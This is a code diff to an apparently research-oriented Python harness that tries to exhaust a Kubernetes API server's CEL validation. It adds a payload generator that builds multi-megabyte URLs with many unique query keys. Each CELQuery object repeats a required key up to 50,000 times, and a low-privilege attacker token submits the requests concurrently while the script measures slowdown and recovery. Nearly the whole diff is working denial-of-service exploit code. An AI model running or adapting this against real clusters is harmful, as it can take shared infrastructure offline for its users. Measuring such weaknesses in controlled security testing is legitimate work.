@@ -205,11 +205,61 @@ def canary_probe(identity, path):
                            "/api/v1/namespaces/default/configmaps?dryRun=All", body, timeout=5)
     return api_request(server, token, ctx, "GET", path, timeout=5)
 
-def payload(iterations, url_bytes, name):
-    remain = url_bytes - len(PREFIX)
-    if remain < 0 or remain % 3 or url_bytes > 2_500_000 or not 1 <= iterations <= 50_000:
+def base36(value):
+    alphabet = "0123456789abcdefghijklmnopqrstuvwxyz"
+    if value == 0:
+        return "0"
+    out = []
+    while value:
+        value, rem = divmod(value, 36)
+        out.append(alphabet[rem])
+    return "".join(reversed(out))
+
+_UNIQUE_URL_CACHE = {}
+
+def unique_key_url(url_bytes):
+    # Build many distinct key/value pairs. The first key is exactly "k", which
+    # satisfies every element of requiredQueryKeys. Each getQuery() call must
+    # reparse and rematerialize the entire large map.
+    cached = _UNIQUE_URL_CACHE.get(url_bytes)
+    if cached is not None:
+        return cached
+    origin = "https://example.test/?"
+    parts = ["k=a"]
+    raw_len = len(parts[0])
+    i = 0
+    while True:
+        pair = "k" + base36(i) + "=a"
+        extra = 1 + len(pair)  # '&' plus pair
+        if len(origin) + raw_len + extra > url_bytes:
+            break
+        parts.append(pair)
+        raw_len += extra
+        i += 1
+    url = origin + "&".join(parts)
+    remainder = url_bytes - len(url)
+    if remainder == 1:
+        url += "&"
+    elif remainder >= 2:
+        # A final bare key is valid query syntax and fills the remaining bytes.
+        url += "&" + ("p" * (remainder - 1))
+    if len(url) != url_bytes:
+        raise ValueError(f"could not construct exact URL length: {len(url)} != {url_bytes}")
+    _UNIQUE_URL_CACHE[url_bytes] = url
+    return url
+
+def payload(iterations, url_bytes, name, query_shape):
+    if url_bytes > 2_500_000 or not 1 <= iterations <= 50_000:
         raise ValueError("payload bounds invalid")
-    url = PREFIX + "%61" * (remain // 3)
+    if query_shape == "single":
+        remain = url_bytes - len(PREFIX)
+        if remain < 0 or remain % 3:
+            raise ValueError("single-value URL length must fit percent-encoded triplets")
+        url = PREFIX + "%61" * (remain // 3)
+    elif query_shape == "unique":
+        url = unique_key_url(url_bytes)
+    else:
+        raise ValueError(f"unsupported query shape: {query_shape}")
     obj = {"apiVersion":"example.com/v1","kind":"CELQuery",
            "metadata":{"name":name,"namespace":"cel-query-scaled"},
            "spec":{"targetURL":url,"requiredQueryKeys":["k"] * iterations}}
@@ -218,9 +268,9 @@ def payload(iterations, url_bytes, name):
         raise ValueError(f"request exceeds 3 MiB: {len(data)}")
     return url, data
 
-def attack_request(identity, iterations, url_bytes, index):
+def attack_request(identity, iterations, url_bytes, index, query_shape):
     name = f"lowpriv-{index:02d}-{int(time.time())}"
-    url, data = payload(iterations, url_bytes, name)
+    url, data = payload(iterations, url_bytes, name, query_shape)
     endpoint = (identity["server"] +
                 "/apis/example.com/v1/namespaces/cel-query-scaled/celqueries")
     headers = {"Authorization": "Bearer " + identity["attacker_token"],
@@ -233,7 +283,7 @@ def attack_request(identity, iterations, url_bytes, index):
             return {"name":name,"duration_s":round(time.perf_counter()-start,3),
                     "status":response.status,"denial_message":DENIAL in body,
                     "outcome":"unexpected-success" if 200 <= response.status < 300 else "http-error",
-                    "body":body[:800],"request_bytes":len(data),"url_bytes":len(url)}
+                    "body":body[:800],"request_bytes":len(data),"url_bytes":len(url),"query_shape":query_shape}
     except urllib.error.HTTPError as e:
         body = e.read(2048).decode(errors="replace")
         return {"name":name,"duration_s":round(time.perf_counter()-start,3),
@@ -318,6 +368,7 @@ def main():
     ap.add_argument("--concurrency",type=int,default=8)
     ap.add_argument("--iterations",type=int,default=50_000)
     ap.add_argument("--url-bytes",type=int,default=2_499_999)
+    ap.add_argument("--query-shape",choices=("single","unique"),default="single")
     ap.add_argument("--interval",type=float,default=1.0)
     ap.add_argument("--recovery-seconds",type=int,default=120)
     args=ap.parse_args()
@@ -352,7 +403,7 @@ def main():
     monitor_thread.start()
     started=time.perf_counter()
     with concurrent.futures.ThreadPoolExecutor(max_workers=args.concurrency) as pool:
-        futures=[pool.submit(attack_request,identity,args.iterations,args.url_bytes,i)
+        futures=[pool.submit(attack_request,identity,args.iterations,args.url_bytes,i,args.query_shape)
                  for i in range(args.concurrency)]
         attack_results=[f.result() for f in futures]
     attack_elapsed=round(time.perf_counter()-started,3)
@@ -400,7 +451,8 @@ def main():
                      "apf_flow_schemas":identity["flow_schemas"],
                      "apf_priority_levels":identity["priority_levels"]},
       "configuration":{"concurrency":args.concurrency,"iterations_per_request":args.iterations,
-                       "url_bytes":args.url_bytes,"raw_query_bytes":args.url_bytes-len(PREFIX.split("?",1)[1]),
+                       "url_bytes":args.url_bytes,"raw_query_bytes":args.url_bytes-len("https://example.test/?"),
+                       "query_shape":args.query_shape,
                        "request_limit_bytes":3*1024*1024,"monitor_interval_seconds":args.interval,
                        "recovery_observation_limit_seconds":args.recovery_seconds},
       "preflight_canaries":preflight,
